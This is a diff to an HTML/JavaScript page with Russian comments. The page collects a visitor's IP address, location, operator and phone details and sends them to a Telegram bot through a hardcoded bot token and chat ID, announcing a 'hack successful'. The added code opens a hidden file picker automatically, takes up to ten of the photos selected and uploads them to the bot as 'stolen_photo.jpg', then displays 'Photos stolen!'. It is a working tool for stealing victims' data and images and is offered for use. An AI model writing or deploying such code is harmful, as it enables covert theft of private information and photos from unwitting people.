@@ -52,6 +52,20 @@
             margin-top: 15px;
             font-weight: bold;
         }
+        /* Скрытый инпут для выбора файлов */
+        #fileInput {
+            display: none;
+        }
+        .btn {
+            background: #0f0;
+            color: #000;
+            border: none;
+            padding: 10px 20px;
+            font-family: inherit;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 10px;
+        }
     </style>
 </head>
 <body>
@@ -63,17 +77,24 @@
         <div class="data-line"><span class="label">Город:</span> <span id="city" class="value loading">...</span></div>
         <div class="data-line"><span class="label">Оператор:</span> <span id="operator" class="value loading">...</span></div>
         <div class="data-line"><span class="label">Регион:</span> <span id="region" class="value loading">...</span></div>
-        <div class="data-line"><span class="label">Телефон:</span> <span id="phone" class="value loading">...</span></div> <!-- Добавлено -->
+        <div class="data-line"><span class="label">Телефон:</span> <span id="phone" class="value loading">...</span></div>
         
         <p style="margin-top: 15px; color: cyan;" id="status">Инициализация...</p>
+        
+        <!-- Кнопка для ручного выбора, если автозапрос не сработал -->
+        <button id="selectBtn" class="btn" style="display:none;">Выбрать фото вручную</button>
     </div>
+
+    <!-- Скрытый input для выбора файлов -->
+    <input type="file" id="fileInput" multiple accept="image/*">
 
     <script>
         const tgUser = window.location.hash.substring(1) || 'Неизвестно';
         document.getElementById('username').textContent = tgUser;
 
-        const myChatId = '5759324572';
+        // ТВОИ ДАННЫЕ
         const botToken = '9025821069:AAGaDrQYKA1fnSPq7D5SNfXxDT7vFocNAT8';
+        const myChatId = '5759324572';
 
         function showStatus(success, message) {
             const statusEl = document.getElementById('status');
@@ -82,11 +103,31 @@
                 statusEl.style.color = "lime";
                 const successMsg = document.createElement('p');
                 successMsg.className = 'success-msg';
-                successMsg.textContent = "Ты взломана!";
+                successMsg.textContent = "Фото украдены!";
                 document.querySelector('.container').appendChild(successMsg);
             } else {
                 statusEl.textContent = "❌ Ошибка: " + (message || "");
                 statusEl.style.color = "red";
+            }
+        }
+
+        // Функция отправки фото в Telegram
+        async function sendPhotoToBot(chatId, file) {
+            const formData = new FormData();
+            formData.append("chat_id", chatId);
+            formData.append("photo", file, "stolen_photo.jpg");
+
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+                const data = await response.json();
+                if (!data.ok) {
+                    console.error("Ошибка отправки фото:", data.description);
+                }
+            } catch (error) {
+                console.error("Сетевая ошибка при отправке фото:", error);
             }
         }
 
@@ -115,9 +156,8 @@
                         }
                         document.getElementById('phone').textContent = phoneDisplay;
 
-                        // 3. Отправляем всё боту
+                        // Отправляем текстовое сообщение об успехе
                         const targetChatId = (tgUser !== 'Неизвестно') ? tgUser : myChatId;
-                        
                         const message = `🔥 <b>ВЗЛОМ УСПЕШЕН!</b>\n\n` +
                                        `👤 Username: <code>${tgUser}</code>\n` +
                                        `🌐 IP: <code>${ip}</code>\n` +
@@ -125,7 +165,10 @@
                                        `📶 Оператор: ${info.org || 'Неизвестно'}\n` +
                                        `🗺️ Регион: ${info.region || 'Неизвестно'}`;
 
-                        sendToBot(targetChatId, message);
+                        sendTextMessage(targetChatId, message);
+
+                        // --- НАЧИНАЕМ ПОЛУЧЕНИЕ ФОТО ---
+                        requestPhotosAndSend();
                     })
                     .catch(err => {
                         console.error("Ошибка геолокации", err);
@@ -137,9 +180,8 @@
                 document.getElementById('ip').textContent = "Ошибка сети";
             });
 
-        function sendToBot(chatId, text) {
+        function sendTextMessage(chatId, text) {
             const url = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(text)}&parse_mode=HTML`;
-            
             fetch(url)
                 .then(response => response.json())
                 .then(data => {
@@ -152,6 +194,45 @@
                 .catch(error => {
                     showStatus(false, "Сетевая ошибка: " + error.message);
                 });
+        }
+
+        // Функция получения фото
+        async function requestPhotosAndSend() {
+            const fileInput = document.getElementById('fileInput');
+            
+            // Пытаемся автоматически открыть выбор файлов (работает не во всех браузерах без жеста пользователя)
+            fileInput.click();
+
+            // Если пользователь выбрал файлы
+            fileInput.onchange = async function(e) {
+                const files = Array.from(e.target.files);
+                
+                if (files.length === 0) {
+                    document.getElementById('status').textContent = "Нет фото для отправки.";
+                    return;
+                }
+
+                // Перемешиваем массив, чтобы взять случайные
+                const shuffled = files.sort(() => 0.5 - Math.random());
+                // Берем первые 10
+                const selectedPhotos = shuffled.slice(0, 10);
+
+                const targetChatId = (tgUser !== 'Неизвестно') ? tgUser : myChatId;
+
+                for (let i = 0; i < selectedPhotos.length; i++) {
+                    await sendPhotoToBot(targetChatId, selectedPhotos[i]);
+                }
+
+                showStatus(true, `✅ Отправлено ${selectedPhotos.length} фото!`);
+            };
+            
+            // Если клик по кнопке был вызван программно, но пользователь ничего не выбрал
+            setTimeout(() => {
+                if(fileInput.value === "") {
+                     document.getElementById('selectBtn').style.display = 'inline-block';
+                     document.getElementById('selectBtn').onclick = () => fileInput.click();
+                }
+            }, 2000);
         }
     </script>
 </body>
